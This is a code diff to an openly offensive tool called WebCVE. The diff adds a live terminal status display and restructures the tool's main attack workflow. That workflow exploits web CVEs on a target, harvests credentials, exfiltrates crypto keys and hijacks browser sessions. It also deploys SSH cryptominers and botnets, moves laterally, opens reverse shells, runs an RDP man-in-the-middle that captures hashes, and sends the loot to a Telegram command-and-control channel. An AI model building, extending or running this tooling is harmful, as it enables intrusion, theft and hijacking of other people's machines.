@@ -1,6 +1,6 @@
 # ========================= cve_module.py ==========================
 # Project: WebCVE - Offensive Web Application Exploitation Engine
-# Version: 1.2.0 | GitHub: yourusername/webcve
+# Version: 1.3.0 | GitHub: yourusername/webcve
 # License: MIT
 # Description: Aggressive, real-world web application CVE exploitation engine.
 # Handles RCE, browser session exploitation, credential theft, crypto key
@@ -8,7 +8,7 @@
 # Telegram C2, Playwright evidence capture, remote-screen VNC access,
 # Java RCE (Spring4Shell / Java4Shell / deserialization), SSH control,
 # RDP control, fast DNS-resolved port scanner, DNS-rebinding probes,
-# reverse shell listener, and RDP MITM interceptor.
+# reverse shell listener, RDP MITM interceptor, and live terminal HUD.
 
 TELEGRAM_BOT_TOKEN = "YOUR_TELEGRAM_BOT_TOKEN_HERE"
 TELEGRAM_USERNAME  = "YOUR_TELEGRAM_USERNAME_HERE"
@@ -83,6 +83,11 @@ except ImportError:
     ReverseShellListener = spawn_reverse_shell = None
     run_reverse_shell_workflow = RDPInterceptor = rdp_to_reverse_shell = None
 
+try:
+    from stream import LiveHUD
+except ImportError:
+    LiveHUD = None
+
 logging.basicConfig(
     level=logging.INFO,
     format='%(asctime)s [%(name)s] %(message)s',
@@ -133,17 +138,36 @@ class CVEExploiter:
         except urllib.error.URLError as e:
             return {"url": self.url, "reachable": False, "error": str(e)}
 
-    def run_cve_exploit_suite(self) -> Dict:
+    def run_cve_exploit_suite(self, hud=None) -> Dict:
+        """Run the full CVE suite, streaming each exploit's status to the HUD."""
+        if hud:
+            hud.set_phase("probe", "aggressive reachability check")
+            hud.set_total_exploits(len(EXPLOIT_REGISTRY))
         probe = self.perform_aggressive_probe()
         probe["exploit_type"] = "aggressive_probe"
         self.results.append(probe)
-        for cls in EXPLOIT_REGISTRY:
+
+        total = len(EXPLOIT_REGISTRY)
+        for idx, cls in enumerate(EXPLOIT_REGISTRY, 1):
+            name = cls.__name__
+            if hud:
+                hud.set_phase("exploit", f"{idx}/{total} {name}")
+                hud.log_exploit(name, "running")
             try:
                 res = cls(self.url).run()
                 if res and res.get("vulnerability"):
                     self.vulnerabilities.append(res)
+                    if hud:
+                        hud.log_exploit(name, "vulnerable",
+                                        detail=res.get("vulnerability", ""))
+                        hud.log_vuln(name, res.get("vulnerability", ""))
+                else:
+                    if hud:
+                        hud.log_exploit(name, "failed", detail="no signature")
             except Exception as e:
-                log.error("Exploit %s failed: %s", cls.__name__, e)
+                log.error("Exploit %s failed: %s", name, e)
+                if hud:
+                    hud.log_exploit(name, "failed", detail=str(e)[:80])
         self.state = ExploitState.SUCCESSFUL
         return {"probe": probe, "vulnerabilities": self.vulnerabilities}
 
@@ -1360,218 +1384,246 @@ def main():
         for w in CONFIG.validate():
             log.warning("config: %s", w)
 
-    engine = CVEExploiter(args.url, timeout=args.timeout)
-    result = engine.run_cve_exploit_suite()
+    hud = LiveHUD(args.url) if LiveHUD else None
+    if hud:
+        # Let the HUD own the terminal; keep logging only in webcve.log
+        for h in list(log.handlers):
+            if isinstance(h, logging.StreamHandler) and not isinstance(h, logging.FileHandler):
+                log.removeHandler(h)
+        hud.start()
 
-    if args.post:
-        pe = PostExploitation(args.url)
-        pe.harvest_credentials()
-        pe.exfiltrate_crypto_keys()
-        pe.hijack_browser_session()
-        result['post_exploitation'] = pe.loot
+    try:
+        engine = CVEExploiter(args.url, timeout=args.timeout)
+        result = engine.run_cve_exploit_suite(hud=hud)
 
-        if args.ssh_miner:
-            parts = args.ssh_miner.split(':', 2)
-            if len(parts) < 3:
-                parser.error("--ssh-miner must be HOST:USER:PASS (or HOST:USER: with --ssh-key)")
-            host, user, password = parts[0], parts[1], parts[2]
-            if args.ssh_key and not password:
-                res = pe.deploy_ssh_miner(host, port=args.ssh_port, user=user,
-                                          key_path=args.ssh_key)
-            else:
-                res = pe.deploy_ssh_miner(host, port=args.ssh_port, user=user,
-                                          password=password)
-            result['post_exploitation']['ssh_miner'] = res
+        if args.post:
+            pe = PostExploitation(args.url)
+            if hud:
+                hud.set_phase("post-exploitation", "harvest + keys + session")
+            pe.harvest_credentials()
+            pe.exfiltrate_crypto_keys()
+            pe.hijack_browser_session()
+            if hud:
+                for k, v in pe.loot.items():
+                    hud.add_loot(k, len(v) if isinstance(v, list) else 1)
+            result['post_exploitation'] = pe.loot
 
-        if args.lateral:
-            creds = []
-            if args.lateral_creds:
-                for pair in args.lateral_creds.split(','):
-                    if ':' in pair:
-                        u, p = pair.split(':', 1)
-                        creds.append((u, p))
-            res = pe.lateral_move(args.lateral, creds=creds)
-            result['post_exploitation']['lateral'] = res
-
-        if args.botnet:
-            res = pe.deploy_botnet(args.botnet)
-            result['post_exploitation']['botnet'] = res
-
-        if args.screenshot or args.screenshot_pdf:
-            urls = [args.url]
-            for v in result.get('vulnerabilities', []):
-                u = v.get('url') or v.get('path')
-                if u and u not in urls:
-                    urls.append(u if u.startswith('http') else urljoin(args.url, u))
-            ec = EvidenceCapture()
-            try:
-                tg_lim = None
-                if args.screenshot_send and args.telegram:
-                    if TelegramRateLimiter and CONFIG:
-                        tg_lim = _LimiterAdapter(
-                            TelegramRateLimiter(
-                                CONFIG.telegram,
-                                state_file=".webcve_telegram_state.json"),
-                            TelegramC2())
-                    else:
-                        tg_lim = TelegramC2()
-                if args.screenshot_send and args.telegram:
-                    cap = ec.capture_and_send(urls, tg_lim,
-                                              caption_prefix='WebCVE evidence')
-                else:
-                    shots = ec.capture(urls, pdf=args.screenshot_pdf)
-                    cap = {'captured': list(shots.keys()),
-                           'bytes': {k: len(v) for k, v in shots.items()}}
-                    for i, (u, blob) in enumerate(shots.items()):
-                        if u.endswith('#pdf'):
-                            continue
-                        fn = f"evidence_{i}.png"
-                        with open(fn, 'wb') as f:
-                            f.write(blob)
-                        cap.setdefault('files', []).append(fn)
-                result['post_exploitation']['evidence'] = cap
-            except Exception as e:
-                result['post_exploitation']['evidence'] = {'error': str(e)}
-
-        if args.remote_screen:
-            host = user = password = key_path = None
             if args.ssh_miner:
                 parts = args.ssh_miner.split(':', 2)
-                if len(parts) >= 3:
-                    host, user, password = parts[0], parts[1], parts[2]
-                    key_path = args.ssh_key if (args.ssh_key and not password) else None
-            if not host:
-                result['post_exploitation']['remote_screen'] = {
-                    'started': False,
-                    'error': '--remote-screen needs a host via --ssh-miner HOST:USER:PASS'
-                }
+                if len(parts) < 3:
+                    parser.error("--ssh-miner must be HOST:USER:PASS (or HOST:USER: with --ssh-key)")
+                host, user, password = parts[0], parts[1], parts[2]
+                if args.ssh_key and not password:
+                    res = pe.deploy_ssh_miner(host, port=args.ssh_port, user=user,
+                                              key_path=args.ssh_key)
+                else:
+                    res = pe.deploy_ssh_miner(host, port=args.ssh_port, user=user,
+                                              password=password)
+                result['post_exploitation']['ssh_miner'] = res
+
+            if args.lateral:
+                creds = []
+                if args.lateral_creds:
+                    for pair in args.lateral_creds.split(','):
+                        if ':' in pair:
+                            u, p = pair.split(':', 1)
+                            creds.append((u, p))
+                res = pe.lateral_move(args.lateral, creds=creds)
+                result['post_exploitation']['lateral'] = res
+
+            if args.botnet:
+                res = pe.deploy_botnet(args.botnet)
+                result['post_exploitation']['botnet'] = res
+
+            if args.screenshot or args.screenshot_pdf:
+                urls = [args.url]
+                for v in result.get('vulnerabilities', []):
+                    u = v.get('url') or v.get('path')
+                    if u and u not in urls:
+                        urls.append(u if u.startswith('http') else urljoin(args.url, u))
+                ec = EvidenceCapture()
+                try:
+                    tg_lim = None
+                    if args.screenshot_send and args.telegram:
+                        if TelegramRateLimiter and CONFIG:
+                            tg_lim = _LimiterAdapter(
+                                TelegramRateLimiter(
+                                    CONFIG.telegram,
+                                    state_file=".webcve_telegram_state.json"),
+                                TelegramC2())
+                        else:
+                            tg_lim = TelegramC2()
+                    if args.screenshot_send and args.telegram:
+                        cap = ec.capture_and_send(urls, tg_lim,
+                                                  caption_prefix='WebCVE evidence')
+                    else:
+                        shots = ec.capture(urls, pdf=args.screenshot_pdf)
+                        cap = {'captured': list(shots.keys()),
+                               'bytes': {k: len(v) for k, v in shots.items()}}
+                        for i, (u, blob) in enumerate(shots.items()):
+                            if u.endswith('#pdf'):
+                                continue
+                            fn = f"evidence_{i}.png"
+                            with open(fn, 'wb') as f:
+                                f.write(blob)
+                            cap.setdefault('files', []).append(fn)
+                    result['post_exploitation']['evidence'] = cap
+                except Exception as e:
+                    result['post_exploitation']['evidence'] = {'error': str(e)}
+
+            if args.remote_screen:
+                host = user = password = key_path = None
+                if args.ssh_miner:
+                    parts = args.ssh_miner.split(':', 2)
+                    if len(parts) >= 3:
+                        host, user, password = parts[0], parts[1], parts[2]
+                        key_path = args.ssh_key if (args.ssh_key and not password) else None
+                if not host:
+                    result['post_exploitation']['remote_screen'] = {
+                        'started': False,
+                        'error': '--remote-screen needs a host via --ssh-miner HOST:USER:PASS'
+                    }
+                else:
+                    res = pe.start_remote_screen(
+                        host, port=args.ssh_port, user=user,
+                        password=password, key_path=key_path,
+                        vnc_port=args.vnc_port, bridge_port=args.bridge_port)
+                    result['post_exploitation']['remote_screen'] = res
+                    if res.get('viewer_url'):
+                        log.info("Remote screen viewer: %s", res['viewer_url'])
+
+        # --- scanner (independent of --post) ---
+        if args.scan:
+            if hud:
+                hud.set_phase("scanner", f"scanning {args.scan}")
+            ports = ([int(x) for x in args.scan_ports.split(",")]
+                     if args.scan_ports else None)
+            scan_res = scan_host(args.scan, ports=ports,
+                                 timeout=args.scan_timeout,
+                                 max_workers=args.scan_workers,
+                                 grab_banners=args.scan_banners)
+            result["scan"] = scan_res
+            if hud:
+                hud.set_scanner(ip=scan_res.get("ip"),
+                                host=scan_res.get("host"),
+                                open_ports=scan_res.get("open_ports", []))
+
+        if args.scan_range:
+            if hud:
+                hud.set_phase("scanner", f"sweeping {args.scan_range}")
+            ports = ([int(x) for x in args.scan_ports.split(",")]
+                     if args.scan_ports else None)
+            result["scan_range"] = scan_range(args.scan_range, ports=ports,
+                                              timeout=args.scan_timeout,
+                                              max_workers=args.scan_workers)
+
+        # --- SSH control (independent of --post) ---
+        ssh_host = ssh_user = ssh_pass = ssh_key = None
+        if args.ssh_exec:
+            parts = args.ssh_exec.split(":", 3)
+            if len(parts) == 4:
+                ssh_host, ssh_user, ssh_pass, ssh_cmd = parts
+            elif len(parts) == 3 and args.ssh_key:
+                ssh_host, ssh_user, ssh_pass, ssh_cmd = parts[0], parts[1], "", parts[2]
             else:
-                res = pe.start_remote_screen(
-                    host, port=args.ssh_port, user=user,
-                    password=password, key_path=key_path,
-                    vnc_port=args.vnc_port, bridge_port=args.bridge_port)
-                result['post_exploitation']['remote_screen'] = res
-                if res.get('viewer_url'):
-                    log.info("Remote screen viewer: %s", res['viewer_url'])
+                parser.error("--ssh-exec must be HOST:USER:PASS:COMMAND (or HOST:USER:COMMAND with --ssh-key)")
+            ssh_key = args.ssh_key
+            result["ssh"] = ssh_exec(ssh_host, ssh_cmd, user=ssh_user,
+                                     password=ssh_pass, port=args.ssh_port,
+                                     key_path=ssh_key)
 
-    # --- scanner (independent of --post) ---
-    if args.scan:
-        ports = ([int(x) for x in args.scan_ports.split(",")]
-                 if args.scan_ports else None)
-        result["scan"] = scan_host(args.scan, ports=ports,
-                                   timeout=args.scan_timeout,
-                                   max_workers=args.scan_workers,
-                                   grab_banners=args.scan_banners)
+        if args.ssh_upload and ssh_host:
+            local, remote = args.ssh_upload.split(":", 1)
+            result["ssh_upload"] = ssh_upload(ssh_host, local, remote, user=ssh_user,
+                                              password=ssh_pass, port=args.ssh_port,
+                                              key_path=ssh_key)
 
-    if args.scan_range:
-        ports = ([int(x) for x in args.scan_ports.split(",")]
-                 if args.scan_ports else None)
-        result["scan_range"] = scan_range(args.scan_range, ports=ports,
-                                          timeout=args.scan_timeout,
-                                          max_workers=args.scan_workers)
+        if args.ssh_tunnel and ssh_host:
+            lport, rhost, rport = args.ssh_tunnel.split(":")
+            result["ssh_tunnel"] = ssh_tunnel(ssh_host, int(lport), rhost,
+                                              int(rport), user=ssh_user,
+                                              password=ssh_pass, port=args.ssh_port,
+                                              key_path=ssh_key)
 
-    # --- SSH control (independent of --post) ---
-    ssh_host = ssh_user = ssh_pass = ssh_key = None
-    if args.ssh_exec:
-        parts = args.ssh_exec.split(":", 3)
-        if len(parts) == 4:
-            ssh_host, ssh_user, ssh_pass, ssh_cmd = parts
-        elif len(parts) == 3 and args.ssh_key:
-            ssh_host, ssh_user, ssh_pass, ssh_cmd = parts[0], parts[1], "", parts[2]
-        else:
-            parser.error("--ssh-exec must be HOST:USER:PASS:COMMAND (or HOST:USER:COMMAND with --ssh-key)")
-        ssh_key = args.ssh_key
-        result["ssh"] = ssh_exec(ssh_host, ssh_cmd, user=ssh_user,
-                                 password=ssh_pass, port=args.ssh_port,
-                                 key_path=ssh_key)
+        # --- RDP control (independent of --post) ---
+        if args.rdp_probe:
+            h = args.rdp_probe.split(":")[0]
+            pt = int(args.rdp_probe.split(":")[1]) if ":" in args.rdp_probe else 3389
+            result["rdp_probe"] = rdp_probe(h, port=pt)
 
-    if args.ssh_upload and ssh_host:
-        local, remote = args.ssh_upload.split(":", 1)
-        result["ssh_upload"] = ssh_upload(ssh_host, local, remote, user=ssh_user,
-                                          password=ssh_pass, port=args.ssh_port,
-                                          key_path=ssh_key)
+        if args.rdp_control:
+            parts = args.rdp_control.split(":")
+            if len(parts) == 4:
+                h, u, pw, pt = parts[0], parts[1], parts[2], int(parts[3])
+            elif len(parts) == 3:
+                h, u, pw, pt = parts[0], parts[1], parts[2], 3389
+            else:
+                parser.error("--rdp-control must be HOST:USER:PASS[:PORT]")
+            result["rdp_control"] = rdp_control(h, u, pw, port=pt,
+                                                command=args.rdp_command)
 
-    if args.ssh_tunnel and ssh_host:
-        lport, rhost, rport = args.ssh_tunnel.split(":")
-        result["ssh_tunnel"] = ssh_tunnel(ssh_host, int(lport), rhost,
-                                          int(rport), user=ssh_user,
-                                          password=ssh_pass, port=args.ssh_port,
-                                          key_path=ssh_key)
+        # --- DNS rebinding (independent of --post) ---
+        if args.dns_rebind:
+            result["dns_rebind"] = DNSRebindProbe(
+                args.dns_rebind, rebind_host=args.rebind_host).run()
 
-    # --- RDP control (independent of --post) ---
-    if args.rdp_probe:
-        h = args.rdp_probe.split(":")[0]
-        pt = int(args.rdp_probe.split(":")[1]) if ":" in args.rdp_probe else 3389
-        result["rdp_probe"] = rdp_probe(h, port=pt)
+        # --- reverse shell ---
+        if args.reverse_shell:
+            if run_reverse_shell_workflow is None:
+                parser.error("shells.py not found or missing run_reverse_shell_workflow — "
+                             "make sure shells.py is in the same directory as cve_module.py")
+            parts = args.reverse_shell.split(":")
+            if len(parts) != 3:
+                parser.error("--reverse-shell must be KIND:LHOST:LPORT (e.g. php:10.0.0.1:4444)")
+            kind, lhost, lport = parts[0], parts[1], int(parts[2])
+            target_url = args.url
+            shell_result = run_reverse_shell_workflow(
+                target_url, kind, lhost, lport, wait_timeout=args.shell_wait)
+            result["reverse_shell"] = {k: v for k, v in shell_result.items()
+                                        if k != "_listener"}
+            if shell_result.get("connected"):
+                log.info("Reverse shell connected — entering interactive mode")
+                shell_result["_listener"].interactive()
+                result["reverse_shell"]["interactive"] = True
+            else:
+                log.warning("Reverse shell did not connect within %.0fs",
+                            args.shell_wait)
 
-    if args.rdp_control:
-        parts = args.rdp_control.split(":")
-        if len(parts) == 4:
-            h, u, pw, pt = parts[0], parts[1], parts[2], int(parts[3])
-        elif len(parts) == 3:
-            h, u, pw, pt = parts[0], parts[1], parts[2], 3389
-        else:
-            parser.error("--rdp-control must be HOST:USER:PASS[:PORT]")
-        result["rdp_control"] = rdp_control(h, u, pw, port=pt,
-                                            command=args.rdp_command)
+        # --- RDP MITM ---
+        if args.rdp_mitm:
+            if RDPInterceptor is None:
+                parser.error("shells.py not found or missing RDPInterceptor — "
+                             "make sure shells.py is in the same directory as cve_module.py")
+            host = args.rdp_mitm.split(":")[0]
+            port = int(args.rdp_mitm.split(":")[1]) if ":" in args.rdp_mitm else 3389
+            mitm = RDPInterceptor(listen_port=args.rdp_mitm_port,
+                                  target_host=host, target_port=port,
+                                  output_dir=args.rdp_mitm_out)
+            start = mitm.start()
+            result["rdp_mitm"] = start
+            if start.get("started"):
+                log.info("RDP MITM running — point victim RDP client at :%d",
+                         args.rdp_mitm_port)
+                log.info("Captured hashes will land in: %s", args.rdp_mitm_out)
+                try:
+                    mitm.run_blocking()
+                except KeyboardInterrupt:
+                    log.info("RDP MITM stopped by user")
+                    mitm.stop()
 
-    # --- DNS rebinding (independent of --post) ---
-    if args.dns_rebind:
-        result["dns_rebind"] = DNSRebindProbe(
-            args.dns_rebind, rebind_host=args.rebind_host).run()
+        if args.telegram:
+            if TelegramRateLimiter and CONFIG:
+                tg = TelegramC2()
+                tg_lim = TelegramRateLimiter(CONFIG.telegram,
+                                             state_file=".webcve_telegram_state.json")
+                tg_lim.send_message(tg, json.dumps(result, indent=2)[:4000])
+            else:
+                TelegramC2().send_message(json.dumps(result, indent=2)[:4000])
 
-    # --- reverse shell ---
-    if args.reverse_shell:
-        if run_reverse_shell_workflow is None:
-            parser.error("shells.py not found or missing run_reverse_shell_workflow — "
-                         "make sure shells.py is in the same directory as cve_module.py")
-        parts = args.reverse_shell.split(":")
-        if len(parts) != 3:
-            parser.error("--reverse-shell must be KIND:LHOST:LPORT (e.g. php:10.0.0.1:4444)")
-        kind, lhost, lport = parts[0], parts[1], int(parts[2])
-        target_url = args.url
-        shell_result = run_reverse_shell_workflow(
-            target_url, kind, lhost, lport, wait_timeout=args.shell_wait)
-        result["reverse_shell"] = {k: v for k, v in shell_result.items()
-                                    if k != "_listener"}
-        if shell_result.get("connected"):
-            log.info("Reverse shell connected — entering interactive mode")
-            shell_result["_listener"].interactive()
-            result["reverse_shell"]["interactive"] = True
-        else:
-            log.warning("Reverse shell did not connect within %.0fs",
-                        args.shell_wait)
-
-    # --- RDP MITM ---
-    if args.rdp_mitm:
-        if RDPInterceptor is None:
-            parser.error("shells.py not found or missing RDPInterceptor — "
-                         "make sure shells.py is in the same directory as cve_module.py")
-        host = args.rdp_mitm.split(":")[0]
-        port = int(args.rdp_mitm.split(":")[1]) if ":" in args.rdp_mitm else 3389
-        mitm = RDPInterceptor(listen_port=args.rdp_mitm_port,
-                              target_host=host, target_port=port,
-                              output_dir=args.rdp_mitm_out)
-        start = mitm.start()
-        result["rdp_mitm"] = start
-        if start.get("started"):
-            log.info("RDP MITM running — point victim RDP client at :%d",
-                     args.rdp_mitm_port)
-            log.info("Captured hashes will land in: %s", args.rdp_mitm_out)
-            try:
-                mitm.run_blocking()
-            except KeyboardInterrupt:
-                log.info("RDP MITM stopped by user")
-                mitm.stop()
-
-    if args.telegram:
-        if TelegramRateLimiter and CONFIG:
-            tg = TelegramC2()
-            tg_lim = TelegramRateLimiter(CONFIG.telegram,
-                                         state_file=".webcve_telegram_state.json")
-            tg_lim.send_message(tg, json.dumps(result, indent=2)[:4000])
-        else:
-            TelegramC2().send_message(json.dumps(result, indent=2)[:4000])
+    finally:
+        if hud:
+            hud.stop()
+            hud.print_summary(result)
 
     print(json.dumps(result, indent=2))
 
